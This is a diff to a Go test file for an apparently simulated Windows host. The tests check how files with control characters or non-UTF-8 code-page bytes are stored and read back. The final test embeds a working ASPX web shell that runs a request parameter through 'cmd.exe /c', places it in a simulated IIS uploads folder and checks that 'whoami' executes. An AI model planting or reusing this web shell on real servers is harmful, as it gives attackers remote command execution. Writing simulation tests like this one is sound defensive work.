@@ -1,6 +1,8 @@
 package winshell
 
 import (
+	"crypto/sha256"
+	"encoding/hex"
 	"encoding/json"
 	"slices"
 	"strings"
@@ -9,7 +11,7 @@ import (
 	"labrea/internal/shell"
 )
 
-// Bytes that are not plain text (a control character, or not UTF-8) keep only their size and hash,
+// Bytes with NUL or another control character JSON writes in 6 bytes keep only their size and hash,
 // whatever writes them: reading them back fails as an upload's binary does. Plain text stays.
 func TestWriteKeepsPlainText(t *testing.T) {
 	h := testHost(t)
@@ -21,11 +23,55 @@ func TestWriteKeepsPlainText(t *testing.T) {
 	if txt.Data != "tab\there \r\n" {
 		t.Errorf("plain text: %+v", txt)
 	}
-	if inf := FileInfo(nil, "x.txt", []byte("bad \xff byte")); inf.Data != "" || inf.Size != 10 {
-		t.Errorf("not UTF-8: %+v", inf)
+	if inf := FileInfo(nil, "x.txt", []byte("bad \x00 byte")); inf.Data != "" || inf.Size != 10 {
+		t.Errorf("NUL: %+v", inf)
 	}
 	if inf := FileInfo(nil, "x.txt", []byte("line\r\n\ttab é")); inf.Data != "line\r\n\ttab é" {
 		t.Errorf("plain: %+v", inf)
+	}
+}
+
+// A script with bytes that are not UTF-8 (a comment in a code page such as GBK or cp1252) or a
+// form feed is kept as text: those bytes read as U+FFFD, and the size and hash stay the bytes'.
+// type reads it back and the web shell runs it. The quota pays for the text as kept.
+func TestWriteKeepsCodePageText(t *testing.T) {
+	page := "<%@ Page Language=\"C#\" %><% // \xd6\xd0 %>"
+	want := "<%@ Page Language=\"C#\" %><% // \uFFFD %>"
+	sum := sha256.Sum256([]byte(page))
+	if inf := FileInfo(nil, "a.aspx", []byte(page)); inf.Data != want || inf.Size != int64(len(page)) || inf.SHA256 != hex.EncodeToString(sum[:]) {
+		t.Errorf("FileInfo: %+v", inf)
+	}
+	for in, out := range map[string]string{"caf\xe9 au lait": "caf\uFFFD au lait", "page\fbreak\r\n": "page\fbreak\r\n", "a\bb": "a\bb", "a\x01b": "", "a\x00b": ""} {
+		if inf := FileInfo(nil, "x.txt", []byte(in)); inf.Data != out || inf.Size != int64(len(in)) {
+			t.Errorf("FileInfo %q: %+v", in, inf)
+		}
+	}
+	h := testHost(t)
+	dir := `C:\inetpub\bwpay\uploads\kyc`
+	q := h.Quota
+	if e := h.write(dir+`\p.aspx`, page, noInfo); e != "" {
+		t.Fatal(e)
+	}
+	c := h.Changes[dir+`\p.aspx`]
+	if c.Data != want || c.Size != int64(len(page)) || c.SHA256 != hex.EncodeToString(sum[:]) || q-h.Quota != len(want)+len(dir+`\p.aspx`) {
+		t.Errorf("write: %+v, quota %d", c, q-h.Quota)
+	}
+	if o := Run(h, `type `+dir+`\p.aspx`, tools); !strings.Contains(o.Stdout, want) || o.Stderr != "" {
+		t.Errorf("type: %q %q", o.Stdout, o.Stderr)
+	}
+	if e := h.write(dir+`\f.txt`, "a\fb", noInfo); e != "" || h.Files[dir+`\f.txt`] != "a\fb" {
+		t.Errorf("form feed: %q %+v", e, h.Changes[dir+`\f.txt`])
+	}
+	shell := "<%@ Page Language=\"C#\" %><% // \xc3\xfc\xc1\xee cp936\n" +
+		"var p = new System.Diagnostics.ProcessStartInfo(\"cmd.exe\"); p.Arguments = \"/c \" + Request[\"c\"];\n" +
+		"Response.Write(System.Diagnostics.Process.Start(p).StandardOutput.ReadToEnd()); %>"
+	inf := FileInfo(tools, "s.aspx", []byte(shell))
+	if e := h.write(dir+`\s.aspx`, inf.Data, inf); e != "" {
+		t.Fatal(e)
+	}
+	r := Serve(Request{Host: h, Path: dir + `\s.aspx`, Method: "POST", Params: map[string]string{"c": "whoami"}, Tools: tools})
+	if r.Status != 200 || r.Handler.Role != "command" || r.Body != "iis apppool\\bwpay\r\n" {
+		t.Errorf("web shell: %d %q %+v %q", r.Status, r.Error, r.Handler, r.Body)
 	}
 }
 
